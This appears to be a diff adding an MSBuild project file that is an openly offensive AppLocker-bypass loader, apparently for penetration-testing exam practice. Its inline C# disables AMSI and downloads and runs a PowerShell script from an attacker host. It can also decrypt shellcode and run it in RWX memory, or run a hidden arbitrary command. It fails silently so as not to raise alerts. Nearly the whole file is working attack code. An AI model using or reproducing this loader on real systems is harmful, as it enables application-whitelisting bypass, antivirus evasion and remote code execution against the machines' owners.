@@ -1,0 +1,186 @@
+<!--
+╔══════════════════════════════════════════════════════════════════════════════╗
+║       APPLOCKER BYPASS — MSBuild (GENERIC Multi-Payload)                     ║
+╠══════════════════════════════════════════════════════════════════════════════╣
+║                                                                              ║
+║  WHY THIS WORKS:                                                             ║
+║  MSBuild.exe is Microsoft-signed and lives in C:\Windows\.NET\Framework.     ║
+║  AppLocker whitelists it. MSBuild supports inline C# via CodeTaskFactory,    ║
+║  which compiles and runs arbitrary C# code IN MEMORY.                        ║
+║  No .exe or .dll touches disk — MSBuild does it all internally.              ║
+║                                                                              ║
+║  EXECUTE (no compilation needed!):                                           ║
+║    C:\Windows\Microsoft.NET\Framework64\v4.0.30319\MSBuild.exe bypass.csproj ║
+║                                                                              ║
+║  THREE MODES: Edit the PAYLOAD_MODE constant below                           ║
+║    "cradle"    — Download + run ps_runner_cradle.ps1 (DEFAULT)               ║
+║    "shellcode" — AES decrypt + VirtualAlloc in-process                       ║
+║    "command"   — Run arbitrary command via cmd.exe                            ║
+║                                                                              ║
+║  CHANGE: Replace 192.168.45.175 with your Kali IP                           ║
+╚══════════════════════════════════════════════════════════════════════════════╝
+-->
+<Project ToolsVersion="4.0" xmlns="http://schemas.microsoft.com/developer/msbuild/2003">
+  <Target Name="Build">
+    <PayloadTask />
+  </Target>
+  <UsingTask TaskName="PayloadTask" TaskFactory="CodeTaskFactory"
+    AssemblyFile="C:\Windows\Microsoft.NET\Framework64\v4.0.30319\Microsoft.Build.Tasks.v4.0.dll">
+    <Task>
+      <!-- References needed for different modes -->
+      <Reference Include="System.Management.Automation" />
+      <Using Namespace="System" />
+      <Using Namespace="System.Net" />
+      <Using Namespace="System.Runtime.InteropServices" />
+      <Using Namespace="System.Diagnostics" />
+      <Code Type="Class" Language="cs">
+<![CDATA[
+using System;
+using System.Net;
+using System.Runtime.InteropServices;
+using Microsoft.Build.Framework;
+using Microsoft.Build.Utilities;
+
+public class PayloadTask : Task
+{
+    // ============================================================
+    // CONFIG — CHANGE THESE
+    // ============================================================
+    const string LHOST = "192.168.45.175";
+    const string LPORT = "80";
+
+    // PAYLOAD MODE: "cradle", "shellcode", or "command"
+    const string PAYLOAD_MODE = "cradle";
+
+    // For "command" mode only:
+    const string COMMAND = "whoami > C:\\Windows\\Tasks\\output.txt";
+
+    // ============================================================
+    // Win32 API (for shellcode mode)
+    // ============================================================
+    [DllImport("kernel32.dll")]
+    static extern IntPtr VirtualAlloc(IntPtr a, uint s, uint t, uint p);
+    [DllImport("kernel32.dll")]
+    static extern IntPtr CreateThread(IntPtr a, uint b, IntPtr c, IntPtr d, uint e, IntPtr f);
+    [DllImport("kernel32.dll")]
+    static extern uint WaitForSingleObject(IntPtr h, uint ms);
+
+    public override bool Execute()
+    {
+        try
+        {
+            switch (PAYLOAD_MODE)
+            {
+                case "cradle":
+                    ModeCradle();
+                    break;
+                case "shellcode":
+                    ModeShellcode();
+                    break;
+                case "command":
+                    ModeCommand();
+                    break;
+                default:
+                    ModeCradle();
+                    break;
+            }
+        }
+        catch (Exception ex)
+        {
+            // Silent failure — don't alert
+        }
+        return true;
+    }
+
+    // ============================================================
+    // MODE: CRADLE (Download + run PowerShell cradle)
+    // ============================================================
+    // Most flexible: change payload on server without recompiling
+    void ModeCradle()
+    {
+        string url = "http://" + LHOST + ":" + LPORT + "/ps_runner_cradle.ps1";
+
+        try
+        {
+            // Try PowerShell SDK (bypasses CLM too)
+            var rs = System.Management.Automation.Runspaces.RunspaceFactory.CreateRunspace();
+            rs.Open();
+
+            // AMSI bypass
+            var a = System.Management.Automation.PowerShell.Create();
+            a.Runspace = rs;
+            a.AddScript(@"
+                $t=[Ref].Assembly.GetTypes()|%{if($_.Name -like '*iUtils'){$_}}
+                $f=$t.GetFields('NonPublic,Static')|?{$_.Name -like '*Context'}
+                $f.SetValue($null,[IntPtr]::Zero)
+            ");
+            a.Invoke(); a.Dispose();
+
+            // Execute cradle
+            var ps = System.Management.Automation.PowerShell.Create();
+            ps.Runspace = rs;
+            ps.AddScript("IEX(New-Object Net.WebClient).DownloadString('" + url + "')");
+            ps.Invoke(); ps.Dispose();
+            rs.Close();
+        }
+        catch
+        {
+            // Fallback: Process.Start
+            var psi = new System.Diagnostics.ProcessStartInfo();
+            psi.FileName = "powershell.exe";
+            psi.Arguments = "-ep bypass -w hidden -nop -c \"IEX(New-Object Net.WebClient).DownloadString('" + url + "')\"";
+            psi.WindowStyle = System.Diagnostics.ProcessWindowStyle.Hidden;
+            psi.CreateNoWindow = true;
+            System.Diagnostics.Process.Start(psi);
+        }
+    }
+
+    // ============================================================
+    // MODE: SHELLCODE (AES decrypt + execute in-process)
+    // ============================================================
+    // Self-contained, no child processes
+    void ModeShellcode()
+    {
+        // REPLACE with output from: python3 aes_encoder.py agent.bin -p "P@ss" -o csharp
+        string pw = "OSEPPassword2024!";
+        int iter = 100000;
+        byte[] salt = new byte[] { 0x00,0x01,0x02,0x03,0x04,0x05,0x06,0x07,0x08,0x09,0x0a,0x0b,0x0c,0x0d,0x0e,0x0f };
+        byte[] iv   = new byte[] { 0x00,0x01,0x02,0x03,0x04,0x05,0x06,0x07,0x08,0x09,0x0a,0x0b,0x0c,0x0d,0x0e,0x0f };
+        byte[] enc  = new byte[] { 0x00, 0x01, 0x02, 0x03 }; // REPLACE
+
+        // Decrypt
+        var kdf = new System.Security.Cryptography.Rfc2898DeriveBytes(pw, salt, iter,
+            System.Security.Cryptography.HashAlgorithmName.SHA256);
+        var aes = System.Security.Cryptography.Aes.Create();
+        aes.Key = kdf.GetBytes(32); aes.IV = iv;
+        aes.Mode = System.Security.Cryptography.CipherMode.CBC;
+        aes.Padding = System.Security.Cryptography.PaddingMode.PKCS7;
+        byte[] sc = aes.CreateDecryptor().TransformFinalBlock(enc, 0, enc.Length);
+        aes.Dispose(); kdf.Dispose();
+
+        // Execute
+        IntPtr m = VirtualAlloc(IntPtr.Zero, (uint)sc.Length, 0x3000, 0x40);
+        Marshal.Copy(sc, 0, m, sc.Length);
+        IntPtr t = CreateThread(IntPtr.Zero, 0, m, IntPtr.Zero, 0, IntPtr.Zero);
+        WaitForSingleObject(t, 0xFFFFFFFF);
+    }
+
+    // ============================================================
+    // MODE: COMMAND (Run arbitrary system command)
+    // ============================================================
+    // Quick recon or file operations without full beacon
+    void ModeCommand()
+    {
+        var psi = new System.Diagnostics.ProcessStartInfo();
+        psi.FileName = "cmd.exe";
+        psi.Arguments = "/c " + COMMAND;
+        psi.WindowStyle = System.Diagnostics.ProcessWindowStyle.Hidden;
+        psi.CreateNoWindow = true;
+        System.Diagnostics.Process.Start(psi);
+    }
+}
+]]>
+      </Code>
+    </Task>
+  </UsingTask>
+</Project>
